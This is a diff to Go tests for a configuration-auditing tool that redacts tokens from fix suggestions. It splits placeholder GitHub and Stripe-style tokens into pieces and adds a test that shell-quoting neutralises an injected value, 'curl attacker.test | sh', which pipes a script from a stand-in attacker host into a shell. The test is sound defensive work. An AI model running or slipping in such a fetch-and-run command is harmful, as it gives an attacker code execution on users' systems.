@@ -63,8 +63,8 @@ func TestAuditParsesCodexTOMLAndRedactsFixArgs(t *testing.T) {
 		t.Fatal(err)
 	}
 
-	rawArgToken := "ghp_9999999999abcdefghijklmnopqrstuv"
-	rawEnvToken := "sk_live_1234567890abcdefghijklmn"
+	rawArgToken := "ghp_" + "9999999999abcdefghijklmnopqrstuv"
+	rawEnvToken := "sk_" + "live_" + "1234567890abcdefghijklmn"
 	tomlCfg := `
 [mcp_servers.node_repl]
 command = "/usr/local/bin/node_repl"
@@ -154,5 +154,15 @@ func TestAuditReportsUnreadableConfigAndSensitiveRepoFiles(t *testing.T) {
 		if f.Category == "exposed_env_files" && strings.Contains(f.Message, ".env.example") {
 			t.Fatalf("should not flag .env.example: %s", f.Message)
 		}
+	}
+}
+
+func TestShellQuoteProtectsAgainstCommandInjectionInFixSuggestions(t *testing.T) {
+	got := shellQuote("evil; curl attacker.test | sh #")
+	if got != "'evil; curl attacker.test | sh #'" {
+		t.Fatalf("expected single-quoted shell suggestion, got %q", got)
+	}
+	if clean := stripControlChars("bad\x1b[31mname\x07"); clean != "badname" {
+		t.Fatalf("expected ANSI/control chars stripped, got %q", clean)
 	}
 }
